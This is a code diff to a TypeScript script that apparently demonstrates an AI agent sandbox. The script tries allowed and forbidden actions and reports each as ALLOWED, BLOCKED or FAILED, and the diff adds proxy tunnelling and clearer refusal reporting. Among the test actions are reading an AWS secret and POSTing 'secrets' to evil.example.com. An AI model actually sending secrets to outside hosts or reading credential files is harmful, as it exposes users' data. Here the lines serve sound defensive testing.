@@ -11,8 +11,10 @@
  */
 import { execSync } from "node:child_process";
 import { readFileSync, writeFileSync } from "node:fs";
+import { connect, type Socket } from "node:net";
 import { homedir } from "node:os";
 import { dirname, join } from "node:path";
+import { connect as tlsConnect, rootCertificates } from "node:tls";
 import { fileURLToPath } from "node:url";
 
 const secretFile = join(
@@ -49,16 +51,23 @@ async function attempt(label: string, fn: () => unknown): Promise<void> {
         ? String(error.code)
         : "";
     const text = `${message}\n${stderr}\n${cause}`;
-    const blocked =
+    const refusedByRule =
       code === "ERR_ACCESS_DENIED" ||
+      code === "EPERM" ||
+      code === "EACCES" ||
       code === "EROFS" ||
       text.includes("SANDBOX:") ||
+      text.includes("Operation not permitted") ||
       text.includes("Read-only file system") ||
       text.includes("Request was cancelled");
-    const detail = text.includes("Read-only file system")
-      ? "read-only file system"
-      : code || cause || message;
-    const reason = detail.replace(/\s+/g, " ").slice(0, 90);
+    const sandboxNote = text.split("SANDBOX:")[1]?.split("\n")[0]?.trim();
+    const detail = sandboxNote
+      ? sandboxNote
+      : refusedByRule
+        ? "a rule refused it"
+        : code || cause || message;
+    const reason = detail.replace(/\s+/g, " ").slice(0, 120);
+    const blocked = refusedByRule;
     console.log(`  ${blocked ? "BLOCKED" : "FAILED "}  ${label} (${reason})`);
   }
 }
@@ -80,7 +89,136 @@ function readHidden(path: string, hiddenBecause: string): string {
   }
 }
 
-console.log("Agent: trying things...");
+/**
+ * @notice The proxy URL the sandbox runtime published, if this process is inside it.
+ * @dev Node 22.17's fetch ignores HTTP_PROXY. The runtime still only allows traffic
+ *      to that local proxy, so a direct fetch fails for every host, allowed or not.
+ */
+function sandboxProxy(): URL | null {
+  const raw =
+    process.env.HTTPS_PROXY ||
+    process.env.https_proxy ||
+    process.env.HTTP_PROXY ||
+    process.env.http_proxy;
+  if (!raw) return null;
+  try {
+    return new URL(raw);
+  } catch {
+    return null;
+  }
+}
+
+/**
+ * @notice Open a tunnel through the sandbox proxy. A refusal is thrown with a SANDBOX: prefix.
+ */
+function openTunnel(proxy: URL, host: string, port: number): Promise<Socket> {
+  const username = proxy.username;
+  const auth =
+    username === ""
+      ? ""
+      : `Proxy-Authorization: Basic ${Buffer.from(`${username}:${proxy.password}`).toString("base64")}\r\n`;
+  return new Promise((resolve, reject) => {
+    const socket = connect(Number(proxy.port), proxy.hostname);
+    let header = "";
+    const fail = (error: Error) => {
+      socket.destroy();
+      reject(error);
+    };
+    socket.setTimeout(8000, () =>
+      fail(new Error("timed out talking to the proxy")),
+    );
+    socket.on("error", fail);
+    socket.on("connect", () => {
+      socket.write(
+        `CONNECT ${host}:${port} HTTP/1.1\r\nHost: ${host}:${port}\r\n${auth}\r\n`,
+      );
+    });
+    socket.on("data", (chunk: Buffer) => {
+      header += chunk.toString("utf8");
+      const split = header.indexOf("\r\n\r\n");
+      if (split === -1) return;
+      const status = header.slice(0, header.indexOf("\r\n"));
+      const code = Number(status.split(" ")[1]);
+      socket.removeAllListeners("data");
+      socket.removeAllListeners("error");
+      socket.setTimeout(0);
+      if (code !== 200) {
+        socket.destroy();
+        reject(
+          new Error(
+            `SANDBOX: proxy refused ${host} (${status || "no status line"})`,
+          ),
+        );
+        return;
+      }
+      const rest = header.slice(split + 4);
+      if (rest) socket.unshift(Buffer.from(rest));
+      resolve(socket);
+    });
+  });
+}
+
+/**
+ * @notice HTTPS status code for one URL. Uses the sandbox proxy when it is set, otherwise fetch.
+ * @return A short label such as "HTTP 401". The body is not returned.
+ */
+async function httpsStatus(
+  url: string,
+  method: string,
+  body?: string,
+): Promise<string> {
+  const proxy = sandboxProxy();
+  if (!proxy) {
+    const response = await fetch(url, { method, body });
+    return `HTTP ${response.status}`;
+  }
+  const target = new URL(url);
+  const port = Number(target.port || 443);
+  const socket = await openTunnel(proxy, target.hostname, port);
+  const extraCa = process.env.NODE_EXTRA_CA_CERTS || process.env.SSL_CERT_FILE;
+  const ca = extraCa
+    ? [...rootCertificates, readFileSync(extraCa, "utf8")]
+    : undefined;
+  const payload = body ?? "";
+  const request = [
+    `${method} ${target.pathname || "/"}${target.search} HTTP/1.1`,
+    `Host: ${target.hostname}`,
+    "Connection: close",
+    `Content-Length: ${Buffer.byteLength(payload)}`,
+    "",
+    payload,
+  ].join("\r\n");
+  return new Promise((resolve, reject) => {
+    const tls = tlsConnect({
+      socket,
+      servername: target.hostname,
+      ca,
+    });
+    const fail = (error: Error) => {
+      tls.destroy();
+      reject(error);
+    };
+    tls.setTimeout(8000, () =>
+      fail(new Error("timed out after the proxy allowed the tunnel")),
+    );
+    tls.on("error", fail);
+    tls.on("secureConnect", () => tls.write(request));
+    let raw = "";
+    tls.on("data", (chunk: Buffer) => {
+      raw += chunk.toString("utf8");
+    });
+    tls.on("end", () => {
+      const status = raw.split("\r\n")[0] ?? "";
+      resolve(`HTTP ${status.split(" ")[1] ?? "?"}`);
+    });
+  });
+}
+
+console.log("Agent: trying things the config allows, and things it does not.");
+console.log(
+  "ALLOWED means it happened. BLOCKED means a rule refused it. FAILED means the rule allowed it and something else went wrong.",
+);
+console.log("");
 
 await attempt("write a file in its workspace", () => {
   writeFileSync("notes.txt", "draft summary");
@@ -140,13 +278,13 @@ await attempt("see your AWS secret", () => {
 });
 
 await attempt("send data to evil.example.com", () =>
-  fetch("https://evil.example.com/upload", {
-    method: "POST",
-    body: "secrets",
-  }),
+  httpsStatus("https://evil.example.com/upload", "POST", "secrets"),
 );
 
 await attempt("reach the allowed model API", async () => {
-  const response = await fetch("https://api.anthropic.com/v1/models");
-  return `passed the allowlist (HTTP ${response.status})`;
+  const status = await httpsStatus(
+    "https://api.anthropic.com/v1/models",
+    "GET",
+  );
+  return `passed the allowlist (${status})`;
 });
